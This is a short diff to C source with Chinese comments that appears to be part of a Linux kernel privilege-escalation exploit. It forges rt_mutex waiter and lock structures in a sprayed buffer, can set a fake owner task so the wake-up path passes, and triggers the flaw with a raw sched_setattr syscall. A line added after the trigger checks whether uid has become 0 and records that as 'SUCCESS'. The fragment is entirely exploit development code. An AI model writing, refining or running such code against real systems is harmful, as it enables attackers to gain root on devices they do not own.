@@ -2747,7 +2747,8 @@ static void stamp_waiter(void)
             *(uint64_t *)(buf + 0x28) = 0;      /* wait_lock（低32位=0 ⇒ trylock 成功） */
             *(uint64_t *)(buf + 0x38) = 0;      /* lk+0x10 rb_node = 0 */
             *(uint64_t *)(buf + 0x40) = 0;      /* lk+0x18 rb_leftmost = 0 */
-            *(uint64_t *)(buf + 0x48) = 0;      /* lk+0x20 owner = 0 */
+            *(uint64_t *)(buf + 0x48) = getenv("G12_OWNER_TASK")
+                ? (uint64_t)g_task : 0;        /* lk+0x20 owner（★A587: 可设成合法 task 让唤醒路径通过） */
             *(uint64_t *)(buf + 0x80) = _proto; /* waiter.pc = 写入值 */
             *(uint64_t *)(buf + 0x88) = getenv("G12_SENTINEL")
                 ? (uint64_t)strtoull(getenv("G12_SENTINEL"), NULL, 0)   /* ★A582: 唯一哨兵，自证落地 */
@@ -2976,6 +2977,9 @@ static void *trig_thread_fn(void *arg)
     /* ★A580b: 只触发一次 —— 第一次 erase 已改写树，重复触发会读到被改过的树（KP1977 fault 在 +0x20） */
     g_trig_ret = (int)syscall(274, (int)g_tid_w, &sa, 0);
     g_trig_errno = errno;
+    /* ★A587: sched_setattr 一返回就立刻自证 uid —— 即使随后整机崩，证据已落盘 */
+    { int _uv = (int)syscall(SYS_getuid);
+      char _bv[96]; snprintf(_bv, sizeof _bv, "trig-verify uid=%d (0=SUCCESS)", _uv); mark(_bv); }
     g_trig_done = 1; __sync_synchronize();
     for (;;) __asm__ __volatile__("yield" ::: "memory");
     return 0;
